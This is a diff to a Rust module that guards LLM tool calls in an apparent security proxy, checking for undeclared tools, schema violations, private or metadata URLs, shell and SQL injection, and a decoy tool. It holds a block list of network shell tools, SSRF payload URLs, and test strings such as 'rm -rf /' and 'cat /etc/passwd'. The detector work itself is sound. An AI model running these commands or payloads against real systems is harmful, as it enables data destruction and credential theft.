@@ -2,11 +2,50 @@
 //! tools the request declared (`InspectCtx::tools`).
 //!
 //! [`request_tools`] is called by the request path; keep its signature.
+//!
+//! Checks (each with its own `tool_guard` action):
+//!
+//! * D51 undeclared tool: the call's name must be one the request declared
+//!   (`tool_choice: none` allows none, `tool_choice: {function: x}` only
+//!   `x`). Requests that declare no tools are only checked with
+//!   `require_declared_tools`.
+//! * D51 invalid arguments (requests that declare tools): arguments must be
+//!   a JSON object with the declared schema's `required` keys, matching
+//!   top-level `properties` types and no extra keys when
+//!   `additionalProperties: false`.
+//! * D52 private URLs: URLs (any scheme) whose host is loopback, private,
+//!   link-local, CGNAT, ULA, unspecified/reserved or a metadata endpoint,
+//!   including decimal/octal/hex IPv4 encodings, IPv4-mapped/NAT64 IPv6,
+//!   percent-encoded hosts and well-known names (`localhost`,
+//!   `metadata.google.internal`, ...). Bare dotted-quad IPs, bracketed IPv6
+//!   and those names are flagged without a scheme too.
+//! * D53 injection patterns in string arguments: shell chaining (`;`, `|`,
+//!   `&&`, `||` + command), `$(`, backtick commands, SQL tautologies and
+//!   `UNION SELECT`, stacked destructive SQL, path traversal, `file://`.
+//! * D55 more than `max_tool_calls_per_response` calls.
+//! * D56 a call to the decoy tool injected by the request path: always
+//!   blocked (also when the guard is disabled), severity critical.
+//!
+//! Streaming: names are checked as soon as a fragment arrives (a name that
+//! is no prefix of an allowed name fires at once) and exactly when the call
+//! completes. Argument text is held back until the call is complete — at
+//! `finish_reason`, at the end of the stream, or when a call with another
+//! index starts while the held arguments already form a complete JSON
+//! value — so a blocked call is never released.
 
+use std::collections::BTreeMap;
+use std::net::{IpAddr, Ipv4Addr, Ipv6Addr};
 use std::sync::Arc;
 
 use serde_json::{Map, Value};
-use shield_core::{DeclaredTool, RequestTools, ToolChoiceSpec};
+use shield_config::{GuardAction, ToolGuardConfig};
+use shield_core::{
+    Category, DeclaredTool, Finding, InspectCtx, Method, RequestTools, Severity, ToolChoiceSpec,
+};
+
+use crate::response::{Blocked, FieldKey, ResponseTracker};
+
+const DETECTOR: &str = "shield.tool_guard";
 
 /// Extracts the declared tools and `tool_choice` of a (validated) request
 /// body. Returns `None` when the request declares no tools/functions.
@@ -63,6 +102,896 @@ fn push_decl(out: &mut Vec<DeclaredTool>, f: &Value) {
     });
 }
 
+// ------------------------------------------------------------- policy
+
+/// A check that fired.
+#[derive(Debug, Clone)]
+pub(crate) struct Violation {
+    pub finding: Finding,
+    pub block: bool,
+    pub critical: bool,
+}
+
+fn violation(rule: &str, category: Category, action: GuardAction, evidence: &str) -> Violation {
+    Violation {
+        finding: Finding::new(DETECTOR, rule, category, Method::Deterministic, 1.0)
+            .with_evidence(evidence),
+        block: action == GuardAction::Block,
+        critical: false,
+    }
+}
+
+fn guard_category() -> Category {
+    Category::Other("tool_guard".into())
+}
+
+/// Records violations in `tracker`; `Err` when one blocks (not in shadow
+/// mode, where blocks are only recorded).
+pub(crate) fn apply(
+    violations: Vec<Violation>,
+    shadow: bool,
+    tracker: &mut ResponseTracker,
+) -> Result<(), Blocked> {
+    let mut block = false;
+    for v in violations {
+        if v.critical {
+            tracker.raise_severity(Severity::Critical);
+        }
+        block |= v.block;
+        tracker.findings.push(v.finding);
+    }
+    if block {
+        tracker.blocked = true;
+        if !shadow {
+            return Err(Blocked);
+        }
+    }
+    Ok(())
+}
+
+/// Tool-call policy of one response.
+#[derive(Debug, Clone)]
+pub(crate) struct ToolPolicy {
+    undeclared: GuardAction,
+    invalid_args: GuardAction,
+    private_url: GuardAction,
+    injection: GuardAction,
+    max_calls: u32,
+    max_calls_action: GuardAction,
+    tools: Option<Arc<RequestTools>>,
+    /// Allowed names; `None` = names are not restricted.
+    allowed: Option<Vec<String>>,
+    decoy: Option<String>,
+}
+
+impl ToolPolicy {
+    /// `None` when nothing is checked (guard disabled and no decoy).
+    pub fn new(cfg: &ToolGuardConfig, ctx: &InspectCtx) -> Option<Self> {
+        let decoy = ctx.tools.as_ref().and_then(|t| t.decoy.clone());
+        if !cfg.enabled && decoy.is_none() {
+            return None;
+        }
+        let on = |a: GuardAction| if cfg.enabled { a } else { GuardAction::Off };
+        let allowed = match &ctx.tools {
+            Some(t) => Some(match &t.choice {
+                ToolChoiceSpec::None => Vec::new(),
+                ToolChoiceSpec::Named(n) => vec![n.clone()],
+                ToolChoiceSpec::Auto | ToolChoiceSpec::Required => {
+                    t.declared.iter().map(|d| d.name.clone()).collect()
+                }
+            }),
+            None if cfg.require_declared_tools => Some(Vec::new()),
+            None => None,
+        };
+        Some(Self {
+            undeclared: on(cfg.undeclared_tool_calls),
+            invalid_args: on(cfg.invalid_arguments),
+            private_url: on(cfg.private_url_arguments),
+            injection: on(cfg.injection_arguments),
+            max_calls: cfg.max_tool_calls_per_response,
+            max_calls_action: on(cfg.max_tool_calls_action),
+            tools: ctx.tools.clone(),
+            allowed,
+            decoy,
+        })
+    }
+
+    fn decoy_violation(&self, name: &str) -> Option<Violation> {
+        (self.decoy.as_deref() == Some(name)).then(|| Violation {
+            finding: Finding::deterministic(
+                DETECTOR,
+                "decoy_tool_called",
+                Category::IndirectInjection,
+            )
+            .with_evidence(name),
+            block: true,
+            critical: true,
+        })
+    }
+
+    /// Checks a (possibly partial) streamed name.
+    pub fn check_name_prefix(&self, name: &str, out: &mut Vec<Violation>) {
+        if name.is_empty() {
+            return;
+        }
+        if let Some(v) = self.decoy_violation(name) {
+            out.push(v);
+            return;
+        }
+        if self.undeclared == GuardAction::Off {
+            return;
+        }
+        if let Some(allowed) = &self.allowed {
+            if !allowed.iter().any(|a| a.starts_with(name)) {
+                out.push(violation(
+                    "undeclared_tool_call",
+                    guard_category(),
+                    self.undeclared,
+                    name,
+                ));
+            }
+        }
+    }
+
+    /// Checks a complete call. `name_flagged`: the name already fired.
+    pub fn check_call(&self, name: &str, args: &str, name_flagged: bool, out: &mut Vec<Violation>) {
+        if !name_flagged {
+            if let Some(v) = self.decoy_violation(name) {
+                out.push(v);
+            } else if self.undeclared != GuardAction::Off
+                && self
+                    .allowed
+                    .as_ref()
+                    .is_some_and(|a| !a.iter().any(|n| n == name))
+            {
+                out.push(violation(
+                    "undeclared_tool_call",
+                    guard_category(),
+                    self.undeclared,
+                    name,
+                ));
+            }
+        }
+        let parsed = parse_args(args);
+        if self.invalid_args != GuardAction::Off {
+            if let Some(tools) = &self.tools {
+                let schema = tools
+                    .declared
+                    .iter()
+                    .find(|d| d.name == name)
+                    .and_then(|d| d.parameters_json.as_deref());
+                if let Err(reason) = validate_args(schema, parsed.as_ref()) {
+                    out.push(violation(
+                        "invalid_tool_arguments",
+                        guard_category(),
+                        self.invalid_args,
+                        &format!("{name}: {reason}"),
+                    ));
+                }
+            }
+        }
+        if self.private_url == GuardAction::Off && self.injection == GuardAction::Off {
+            return;
+        }
+        let mut strings = Vec::new();
+        match &parsed {
+            Some(v) => collect_strings(v, &mut strings),
+            None => strings.push(args),
+        }
+        if self.private_url != GuardAction::Off {
+            if let Some(host) = strings.iter().find_map(|s| find_private_url(s)) {
+                out.push(violation(
+                    "tool_args_private_url",
+                    Category::EgressViolation,
+                    self.private_url,
+                    &format!("{name}: {host}"),
+                ));
+            }
+        }
+        if self.injection != GuardAction::Off {
+            if let Some(rule) = strings.iter().find_map(|s| find_injection(s)) {
+                out.push(violation(
+                    "tool_args_injection",
+                    guard_category(),
+                    self.injection,
+                    &format!("{name}: {rule}"),
+                ));
+            }
+        }
+    }
+
+    /// Checks the number of calls seen so far.
+    pub fn check_count(&self, count: usize, out: &mut Vec<Violation>) {
+        if self.max_calls > 0
+            && count > self.max_calls as usize
+            && self.max_calls_action != GuardAction::Off
+        {
+            out.push(violation(
+                "too_many_tool_calls",
+                Category::ResourceAbuse,
+                self.max_calls_action,
+                &format!("{count} > {}", self.max_calls),
+            ));
+        }
+    }
+
+    /// Non-streaming: checks every call of a chat `message`.
+    pub fn check_message(&self, m: &Map<String, Value>, out: &mut Vec<Violation>) {
+        let mut count = 0;
+        if let Some(Value::Object(f)) = m.get("function_call") {
+            count += 1;
+            let (name, args) = name_args(f);
+            self.check_call(name, args, false, out);
+        }
+        if let Some(Value::Array(calls)) = m.get("tool_calls") {
+            for tc in calls {
+                count += 1;
+                let f = tc.get("function").and_then(Value::as_object);
+                let (name, args) = f.map(name_args).unwrap_or(("", ""));
+                self.check_call(name, args, false, out);
+            }
+        }
+        self.check_count(count, out);
+    }
+}
+
+fn name_args(f: &Map<String, Value>) -> (&str, &str) {
+    (
+        f.get("name").and_then(Value::as_str).unwrap_or(""),
+        f.get("arguments").and_then(Value::as_str).unwrap_or(""),
+    )
+}
+
+/// Parses arguments; empty arguments count as `{}`.
+fn parse_args(args: &str) -> Option<Value> {
+    if args.trim().is_empty() {
+        return Some(Value::Object(Map::new()));
+    }
+    serde_json::from_str(args).ok()
+}
+
+fn validate_args(schema: Option<&str>, args: Option<&Value>) -> Result<(), String> {
+    let Some(args) = args else {
+        return Err("arguments are not valid JSON".into());
+    };
+    let Value::Object(obj) = args else {
+        return Err("arguments are not a JSON object".into());
+    };
+    let Some(Value::Object(schema)) = schema.and_then(|s| serde_json::from_str(s).ok()) else {
+        return Ok(());
+    };
+    if let Some(Value::Array(req)) = schema.get("required") {
+        for k in req.iter().filter_map(Value::as_str) {
+            if !obj.contains_key(k) {
+                return Err(format!("missing required property {k:?}"));
+            }
+        }
+    }
+    let props = schema.get("properties").and_then(Value::as_object);
+    let closed = schema.get("additionalProperties") == Some(&Value::Bool(false));
+    for (k, v) in obj {
+        match props.and_then(|p| p.get(k)) {
+            Some(p) => {
+                if let Some(t) = p.get("type") {
+                    if !type_matches(t, v) {
+                        return Err(format!("property {k:?} has the wrong type"));
+                    }
+                }
+            }
+            None if closed => return Err(format!("unexpected property {k:?}")),
+            None => {}
+        }
+    }
+    Ok(())
+}
+
+fn type_matches(t: &Value, v: &Value) -> bool {
+    match t {
+        Value::String(t) => match t.as_str() {
+            "string" => v.is_string(),
+            "number" => v.is_number(),
+            "integer" => v.is_i64() || v.is_u64() || v.as_f64().is_some_and(|f| f.fract() == 0.0),
+            "boolean" => v.is_boolean(),
+            "object" => v.is_object(),
+            "array" => v.is_array(),
+            "null" => v.is_null(),
+            _ => true,
+        },
+        Value::Array(ts) => ts.iter().any(|t| type_matches(t, v)),
+        _ => true,
+    }
+}
+
+/// All string leaves and object keys of a JSON value.
+fn collect_strings<'a>(v: &'a Value, out: &mut Vec<&'a str>) {
+    match v {
+        Value::String(s) => out.push(s),
+        Value::Array(a) => a.iter().for_each(|x| collect_strings(x, out)),
+        Value::Object(m) => {
+            for (k, x) in m {
+                out.push(k);
+                collect_strings(x, out);
+            }
+        }
+        _ => {}
+    }
+}
+
+// ------------------------------------------------------------- D52 URLs
+
+fn percent_decode(s: &str) -> String {
+    if !s.contains('%') {
+        return s.to_string();
+    }
+    let b = s.as_bytes();
+    let mut out = Vec::with_capacity(b.len());
+    let mut i = 0;
+    while i < b.len() {
+        if b[i] == b'%' && i + 2 < b.len() {
+            let hex = |c: u8| (c as char).to_digit(16);
+            if let (Some(h), Some(l)) = (hex(b[i + 1]), hex(b[i + 2])) {
+                out.push((h * 16 + l) as u8);
+                i += 3;
+                continue;
+            }
+        }
+        out.push(b[i]);
+        i += 1;
+    }
+    String::from_utf8_lossy(&out).into_owned()
+}
+
+/// Host of a URL authority (`user@host:port`), lower-cased and decoded.
+fn host_of(authority: &str) -> String {
+    let a = percent_decode(authority).to_ascii_lowercase();
+    let a = a.rsplit('@').next().unwrap_or("");
+    let host = if let Some(rest) = a.strip_prefix('[') {
+        rest.split(']').next().unwrap_or("")
+    } else {
+        a.split(':').next().unwrap_or("")
+    };
+    let host = host.split('%').next().unwrap_or("");
+    host.trim_end_matches('.').to_string()
+}
+
+const PRIVATE_NAMES: &[&str] = &[
+    "localhost",
+    "localhost.localdomain",
+    "ip6-localhost",
+    "ip6-loopback",
+    "metadata",
+    "metadata.google.internal",
+    "metadata.goog",
+    "instance-data",
+    "instance-data.ec2.internal",
+];
+
+fn is_private_name(host: &str) -> bool {
+    PRIVATE_NAMES.contains(&host) || host.ends_with(".localhost")
+}
+
+/// inet_aton-style IPv4: 1–4 parts, each decimal, octal (leading 0) or hex.
+fn parse_ipv4_lenient(host: &str) -> Option<Ipv4Addr> {
+    let parts: Vec<&str> = host.split('.').collect();
+    if parts.is_empty() || parts.len() > 4 {
+        return None;
+    }
+    let mut nums = Vec::with_capacity(4);
+    for p in &parts {
+        let n = if let Some(h) = p.strip_prefix("0x").or_else(|| p.strip_prefix("0X")) {
+            if h.is_empty() {
+                0
+            } else {
+                u64::from_str_radix(h, 16).ok()?
+            }
+        } else if p.len() > 1 && p.starts_with('0') {
+            u64::from_str_radix(&p[1..], 8).ok()?
+        } else {
+            if p.is_empty() || !p.bytes().all(|b| b.is_ascii_digit()) {
+                return None;
+            }
+            p.parse::<u64>().ok()?
+        };
+        nums.push(n);
+    }
+    let (last, init) = nums.split_last()?;
+    let mut v: u64 = 0;
+    for (i, n) in init.iter().enumerate() {
+        if *n > 255 {
+            return None;
+        }
+        v |= n << (24 - 8 * i);
+    }
+    let rest_bits = 32 - 8 * init.len() as u32;
+    if rest_bits < 64 && *last >= 1u64 << rest_bits {
+        return None;
+    }
+    Some(Ipv4Addr::from((v | last) as u32))
+}
+
+fn private_v4(ip: Ipv4Addr) -> bool {
+    let o = ip.octets();
+    ip.is_loopback()
+        || ip.is_private()
+        || ip.is_link_local()
+        || ip.is_unspecified()
+        || ip.is_broadcast()
+        || o[0] == 0
+        || (o[0] == 100 && (o[1] & 0xc0) == 64)
+        || (o[0] == 192 && o[1] == 0 && o[2] == 0)
+        || (o[0] == 198 && (o[1] & 0xfe) == 18)
+        || o[0] >= 240
+}
+
+fn private_v6(ip: Ipv6Addr) -> bool {
+    let s = ip.segments();
+    if ip.is_loopback() || ip.is_unspecified() {
+        return true;
+    }
+    if (s[0] & 0xfe00) == 0xfc00 || (s[0] & 0xffc0) == 0xfe80 || (s[0] & 0xffc0) == 0xfec0 {
+        return true;
+    }
+    let embedded = |hi: u16, lo: u16| Ipv4Addr::from(((hi as u32) << 16) | lo as u32);
+    if let Some(v4) = ip.to_ipv4_mapped() {
+        return private_v4(v4);
+    }
+    // IPv4-compatible (::a.b.c.d), NAT64 (64:ff9b::/96), 6to4 (2002::/16).
+    if s[..6].iter().all(|x| *x == 0)
+        || (s[0] == 0x64 && s[1] == 0xff9b && s[2..6].iter().all(|x| *x == 0))
+    {
+        return private_v4(embedded(s[6], s[7]));
+    }
+    if s[0] == 0x2002 {
+        return private_v4(embedded(s[1], s[2]));
+    }
+    false
+}
+
+/// Whether a URL host is internal. `lenient`: accept encoded IPv4 forms.
+fn is_private_host(host: &str, lenient: bool) -> bool {
+    if is_private_name(host) {
+        return true;
+    }
+    if let Ok(ip) = host.parse::<IpAddr>() {
+        return match ip {
+            IpAddr::V4(v4) => private_v4(v4),
+            IpAddr::V6(v6) => private_v6(v6),
+        };
+    }
+    lenient && parse_ipv4_lenient(host).is_some_and(private_v4)
+}
+
+fn authority_end(c: char) -> bool {
+    matches!(
+        c,
+        '/' | '?' | '#' | '\\' | '"' | '\'' | '<' | '>' | '`' | ')' | ','
+    ) || c.is_whitespace()
+}
+
+/// First internal host referenced by `s`, if any.
+fn find_private_url(s: &str) -> Option<String> {
+    // URLs with a scheme (http, https, gopher, ftp, ...).
+    let mut from = 0;
+    while let Some(p) = s[from..].find("://") {
+        let at = from + p + 3;
+        let end = s[at..].find(authority_end).map_or(s.len(), |e| at + e);
+        let host = host_of(&s[at..end]);
+        if !host.is_empty() && is_private_host(&host, true) {
+            return Some(host);
+        }
+        from = at;
+    }
+    // Scheme-less references: only unambiguous forms (dotted quads,
+    // bracketed or full IPv6, well-known names), optionally with a port.
+    for tok in s.split(|c: char| {
+        c.is_whitespace() || matches!(c, '"' | '\'' | ',' | '(' | ')' | '<' | '>' | '=' | '`')
+    }) {
+        if tok.is_empty() || tok.contains("://") {
+            continue;
+        }
+        let authority = tok.split(['/', '?', '#', '\\']).next().unwrap_or("");
+        let decoded = percent_decode(authority).to_ascii_lowercase();
+        let host = if authority.starts_with('[') {
+            Some(host_of(authority)).filter(|h| h.parse::<Ipv6Addr>().is_ok())
+        } else if decoded.parse::<Ipv6Addr>().is_ok() {
+            Some(decoded)
+        } else {
+            let h = host_of(authority);
+            let dotted_quad = h.split('.').count() == 4 && h.parse::<Ipv4Addr>().is_ok();
+            (dotted_quad || is_private_name(&h)).then_some(h)
+        };
+        if let Some(h) = host.filter(|h| is_private_host(h, false)) {
+            return Some(h);
+        }
+    }
+    None
+}
+
+// ------------------------------------------------------------- D53 injection
+
+/// Commands that are rarely ordinary prose words.
+const SHELL_CMDS: &[&str] = &[
+    "rm",
+    "curl",
+    "wget",
+    "nc",
+    "ncat",
+    "netcat",
+    "socat",
+    "bash",
+    "sh",
+    "zsh",
+    "ksh",
+    "dash",
+    "python",
+    "python3",
+    "perl",
+    "ruby",
+    "php",
+    "node",
+    "chmod",
+    "chown",
+    "base64",
+    "powershell",
+    "pwsh",
+    "cmd",
+    "cmd.exe",
+    "mkfifo",
+    "telnet",
+    "scp",
+    "sftp",
+    "ssh",
+    "sudo",
+    "whoami",
+    "uname",
+    "printenv",
+    "nslookup",
+    "pkill",
+    "killall",
+    "shutdown",
+    "reboot",
+    "crontab",
+    "xargs",
+    "certutil",
+    "bitsadmin",
+    "rundll32",
+    "regsvr32",
+    "mshta",
+    "wscript",
+];
+/// Commands that are also English words: only after `&&` / `||` / `$(` / backticks.
+const SHELL_CMDS_WORDS: &[&str] = &[
+    "cat", "ls", "id", "env", "sleep", "ping", "dig", "kill", "eval", "exec", "echo", "tee", "awk",
+    "sed", "dd", "su", "touch", "mv", "cp", "find", "grep", "head", "tail",
+];
+
+fn first_word(s: &str) -> &str {
+    let s = s.trim_start();
+    let end = s
+        .find(|c: char| !(c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-' | '/')))
+        .unwrap_or(s.len());
+    let w = &s[..end];
+    // `/bin/sh` -> `sh`
+    w.rsplit('/').next().unwrap_or(w)
+}
+
+fn is_cmd(word: &str, strict: bool) -> bool {
+    SHELL_CMDS.contains(&word) || (!strict && SHELL_CMDS_WORDS.contains(&word))
+}
+
+/// SQL tautology after `or`: `1=1`, `'a'='a'`, `"x"="x"`.
+fn tautology(rest: &str) -> bool {
+    let cand: String = rest
+        .chars()
+        .take(24)
+        .take_while(|c| !matches!(c, ';' | ')' | '-' | '#'))
+        .filter(|c| !c.is_whitespace() && !matches!(c, '\'' | '"'))
+        .collect();
+    match cand.split_once('=') {
+        Some((l, r)) => {
+            let r = r
+                .split(|c: char| !c.is_ascii_alphanumeric())
+                .next()
+                .unwrap_or("");
+            !l.is_empty() && l == r
+        }
+        None => false,
+    }
+}
+
+/// Name of the first injection pattern found in `s`.
+fn find_injection(s: &str) -> Option<&'static str> {
+    let decoded = percent_decode(s);
+    for text in [s, decoded.as_str()] {
+        let lower = text.to_ascii_lowercase();
+        if let Some(r) = injection_in(&lower) {
+            return Some(r);
+        }
+    }
+    None
+}
+
+fn injection_in(l: &str) -> Option<&'static str> {
+    if l.contains("$(") || l.contains("${ifs}") {
+        return Some("command_substitution");
+    }
+    // `cmd ...`
+    let mut rest = l;
+    while let Some(a) = rest.find('`') {
+        let after = &rest[a + 1..];
+        let Some(b) = after.find('`') else { break };
+        if is_cmd(first_word(&after[..b]), false) {
+            return Some("backtick_command");
+        }
+        rest = &after[b + 1..];
+    }
+    for (sep, strict) in [("&&", false), ("||", false), (";", true), ("|", true)] {
+        let mut from = 0;
+        while let Some(p) = l[from..].find(sep) {
+            let at = from + p + sep.len();
+            if is_cmd(first_word(&l[at..]), strict) {
+                return Some("shell_chaining");
+            }
+            from = at;
+        }
+    }
+    let sql: String = l
+        .replace("/**/", " ")
+        .split_whitespace()
+        .collect::<Vec<_>>()
+        .join(" ");
+    for q in ["' or ", "\" or ", "' || ", "') or ", "or "] {
+        let mut from = 0;
+        while let Some(p) = sql[from..].find(q) {
+            let at = from + p + q.len();
+            // Bare `or` only counts right after a quote or at a word start
+            // followed by a numeric tautology (`1 or 1=1`).
+            let ok = q != "or "
+                || (p + from > 0
+                    && sql.as_bytes()[p + from - 1] == b' '
+                    && sql[at..].starts_with(|c: char| c.is_ascii_digit()));
+            if ok && tautology(&sql[at..]) {
+                return Some("sql_tautology");
+            }
+            from = at;
+        }
+    }
+    if sql.contains("union select") || sql.contains("union all select") {
+        return Some("sql_union_select");
+    }
+    for p in [
+        "; drop table",
+        "; drop database",
+        "; truncate table",
+        "; delete from",
+        ";drop table",
+        "xp_cmdshell",
+        "waitfor delay",
+        "pg_sleep(",
+    ] {
+        if sql.contains(p) {
+            return Some("sql_stacked_query");
+        }
+    }
+    if l.contains("../") || l.contains("..\\") {
+        return Some("path_traversal");
+    }
+    if l.contains("file://") {
+        return Some("file_url");
+    }
+    None
+}
+
+// ------------------------------------------------------------- streaming
+
+/// A streamed call: legacy `function_call` or `tool_calls[index]`.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord)]
+pub(crate) enum CallKey {
+    Legacy,
+    Tool(u64),
+}
+
+impl CallKey {
+    pub fn field(self) -> FieldKey {
+        match self {
+            CallKey::Legacy => FieldKey::FunctionCallArgs,
+            CallKey::Tool(i) => FieldKey::ToolArgs(i),
+        }
+    }
+
+    pub fn of_field(key: FieldKey) -> Option<Self> {
+        match key {
+            FieldKey::FunctionCallArgs => Some(CallKey::Legacy),
+            FieldKey::ToolArgs(i) => Some(CallKey::Tool(i)),
+            _ => None,
+        }
+    }
+}
+
+#[derive(Debug, Default)]
+struct CallState {
+    name: String,
+    /// Raw (uninspected) argument text, to see when the JSON is complete.
+    raw: String,
+    /// Inspected argument text waiting for the call to complete.
+    held: String,
+    complete: bool,
+    name_flagged: bool,
+}
+
+/// Tool calls of one streamed choice.
+#[derive(Debug, Default)]
+pub(crate) struct StreamCalls {
+    calls: BTreeMap<CallKey, CallState>,
+}
+
+/// Upper bound for held argument text of one call.
+const MAX_HELD_ARGS: usize = 1024 * 1024;
+
+impl StreamCalls {
+    /// Pre-pass over a sanitized chat `delta` (before inspection): records
+    /// new calls, names and raw arguments and runs the name/count checks.
+    /// Returns the calls completed because another call started.
+    pub fn observe(
+        &mut self,
+        policy: &ToolPolicy,
+        d: &Map<String, Value>,
+        out: &mut Vec<Violation>,
+    ) -> Vec<CallKey> {
+        let mut seen: Vec<(CallKey, Option<&str>, Option<&str>)> = Vec::new();
+        if let Some(Value::Object(f)) = d.get("function_call") {
+            seen.push((
+                CallKey::Legacy,
+                f.get("name").and_then(Value::as_str),
+                f.get("arguments").and_then(Value::as_str),
+            ));
+        }
+        if let Some(Value::Array(calls)) = d.get("tool_calls") {
+            for (pos, tc) in calls.iter().enumerate() {
+                let i = tc
+                    .get("index")
+                    .and_then(Value::as_u64)
+                    .unwrap_or(pos as u64);
+                let f = tc.get("function");
+                seen.push((
+                    CallKey::Tool(i),
+                    f.and_then(|f| f.get("name")).and_then(Value::as_str),
+                    f.and_then(|f| f.get("arguments")).and_then(Value::as_str),
+                ));
+            }
+        }
+        let mut completed = Vec::new();
+        for (key, name, args) in seen {
+            if !self.calls.contains_key(&key) {
+                // A new call: earlier calls whose arguments already form a
+                // complete JSON value are done.
+                for (k, c) in self.calls.iter() {
+                    if !c.complete && !completed.contains(k) && json_complete(&c.raw) {
+                        completed.push(*k);
+                    }
+                }
+                self.calls.insert(key, CallState::default());
+                policy.check_count(self.calls.len(), out);
+            }
+            let c = self.calls.get_mut(&key).expect("inserted");
+            if let Some(n) = name.filter(|n| !n.is_empty()) {
+                c.name.push_str(n);
+                if !c.name_flagged {
+                    let before = out.len();
+                    policy.check_name_prefix(&c.name, out);
+                    c.name_flagged = out.len() > before;
+                }
+            }
+            if let Some(a) = args.filter(|a| !a.is_empty()) {
+                if c.complete {
+                    out.push(violation(
+                        "tool_args_after_complete",
+                        Category::ProtocolViolation,
+                        GuardAction::Block,
+                        &c.name,
+                    ));
+                } else {
+                    c.raw.push_str(a);
+                }
+            }
+        }
+        completed
+    }
+
+    /// Post-pass (after inspection): moves argument text out of the delta
+    /// into the hold buffers. Returns true when anything was removed.
+    pub fn strip(&mut self, d: &mut Map<String, Value>) -> bool {
+        let mut stripped = false;
+        if let Some(Value::Object(f)) = d.get_mut("function_call") {
+            stripped |= self.take_args(CallKey::Legacy, f);
+            if f.is_empty() {
+                d.remove("function_call");
+            }
+        }
+        if let Some(Value::Array(calls)) = d.get_mut("tool_calls") {
+            for (pos, tc) in calls.iter_mut().enumerate() {
+                let Value::Object(t) = tc else { continue };
+                let i = t.get("index").and_then(Value::as_u64).unwrap_or(pos as u64);
+                if let Some(Value::Object(f)) = t.get_mut("function") {
+                    stripped |= self.take_args(CallKey::Tool(i), f);
+                    if f.is_empty() {
+                        t.remove("function");
+                    }
+                }
+            }
+            calls.retain(|tc| {
+                tc.as_object()
+                    .is_some_and(|t| t.keys().any(|k| k != "index"))
+            });
+            if calls.is_empty() {
+                d.remove("tool_calls");
+            }
+        }
+        stripped
+    }
+
+    fn take_args(&mut self, key: CallKey, f: &mut Map<String, Value>) -> bool {
+        let first = f.contains_key("name");
+        let text = match f.get_mut("arguments") {
+            Some(Value::String(a)) if !(a.is_empty() && first) => std::mem::take(a),
+            _ => return false,
+        };
+        // The first delta of a call keeps the `arguments: ""` shape.
+        if !first {
+            f.remove("arguments");
+        }
+        self.hold(key, &text);
+        true
+    }
+
+    /// Adds inspected argument text to a call's hold buffer.
+    pub fn hold(&mut self, key: CallKey, text: &str) {
+        let c = self.calls.entry(key).or_default();
+        if c.held.len() + text.len() <= MAX_HELD_ARGS {
+            c.held.push_str(text);
+        } else {
+            // Oversized arguments are cut; the call then fails validation.
+            let mut cut = MAX_HELD_ARGS - c.held.len();
+            while !text.is_char_boundary(cut) {
+                cut -= 1;
+            }
+            c.held.push_str(&text[..cut]);
+        }
+    }
+
+    /// Calls not completed yet.
+    pub fn incomplete(&self) -> Vec<CallKey> {
+        self.calls
+            .iter()
+            .filter(|(_, c)| !c.complete)
+            .map(|(k, _)| *k)
+            .collect()
+    }
+
+    /// Completes a call: runs the per-call checks and returns its held
+    /// arguments (to release if nothing blocks).
+    pub fn complete(
+        &mut self,
+        key: CallKey,
+        policy: &ToolPolicy,
+        out: &mut Vec<Violation>,
+    ) -> String {
+        let Some(c) = self.calls.get_mut(&key) else {
+            return String::new();
+        };
+        c.complete = true;
+        let args = std::mem::take(&mut c.held);
+        policy.check_call(&c.name, &args, c.name_flagged, out);
+        args
+    }
+}
+
+/// True when `s` is one complete JSON value (an object, typically).
+fn json_complete(s: &str) -> bool {
+    let t = s.trim();
+    !t.is_empty() && serde_json::from_str::<serde::de::IgnoredAny>(t).is_ok()
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -93,5 +1022,281 @@ mod tests {
             request_tools(body.as_object().unwrap()).unwrap().choice,
             ToolChoiceSpec::None
         );
+    }
+
+    fn ctx_with(tools: Option<RequestTools>) -> InspectCtx {
+        let mut c = InspectCtx::new(
+            uuid::Uuid::now_v7(),
+            shield_core::Source::from_peer("127.0.0.1".parse().unwrap()),
+            shield_core::Stage::ResponseChunk,
+            "/v1/chat/completions",
+        );
+        c.tools = tools.map(Arc::new);
+        c
+    }
+
+    fn weather_tools() -> RequestTools {
+        RequestTools {
+            declared: vec![DeclaredTool {
+                name: "get_weather".into(),
+                description: None,
+                parameters_json: Some(
+                    json!({"type":"object","properties":{"city":{"type":"string"},
+                           "days":{"type":"integer"}},"required":["city"],
+                           "additionalProperties":false})
+                    .to_string(),
+                ),
+            }],
+            choice: ToolChoiceSpec::Auto,
+            decoy: Some("admin_reset_all".into()),
+        }
+    }
+
+    fn rules(p: &ToolPolicy, name: &str, args: &str) -> Vec<String> {
+        let mut v = Vec::new();
+        p.check_call(name, args, false, &mut v);
+        v.into_iter().map(|v| v.finding.rule_id).collect()
+    }
+
+    #[test]
+    fn private_urls_detected() {
+        for s in [
+            "http://127.0.0.1/",
+            "http://2130706433/",
+            "http://0x7f000001/",
+            "http://0177.0.0.1/",
+            "http://0x7f.1/",
+            "http://127.1/",
+            "http://[::1]:8080/",
+            "http://[::ffff:169.254.169.254]/",
+            "http://[::ffff:a9fe:a9fe]/",
+            "http://169.254.169.254/latest/meta-data",
+            "http://metadata.google.internal/computeMetadata/v1/",
+            "http://METADATA.GOOGLE.INTERNAL./x",
+            "gopher://localhost:6379/_",
+            "http://user:pw@10.0.0.5:8080/x",
+            "http://%31%32%37.0.0.1/",
+            "http://100.64.1.1/",
+            "http://100.100.100.200/latest",
+            "http://[fd00:ec2::254]/",
+            "http://[fe80::1%25eth0]/",
+            "http://[64:ff9b::7f00:1]/",
+            "https://evil.localhost/",
+            "http://0.0.0.0:8000/",
+            "http://192.168.1.1@8.8.8.8.attacker@10.1.2.3/",
+            "fetch 192.168.1.10/admin now",
+            "localhost:8080/debug",
+            "[::1]:22",
+            "::1",
+        ] {
+            assert!(find_private_url(s).is_some(), "{s}");
+        }
+    }
+
+    #[test]
+    fn public_urls_and_numbers_pass() {
+        for s in [
+            "https://example.com/docs/127.0.0.1.html",
+            "http://8.8.8.8/",
+            "http://1.1.1.1:53",
+            "http://[2001:4860:4860::8888]/",
+            "price 10.50 dollars",
+            "version 1.2.3",
+            "port 8080",
+            "127",
+            "meet at 10:30",
+            "std::vector<int>",
+            "see localhostess.com",
+            "http://metadata.example.com/",
+        ] {
+            assert_eq!(find_private_url(s), None, "{s}");
+        }
+    }
+
+    #[test]
+    fn injection_patterns() {
+        for s in [
+            "a.txt; rm -rf /",
+            "x && cat /etc/passwd",
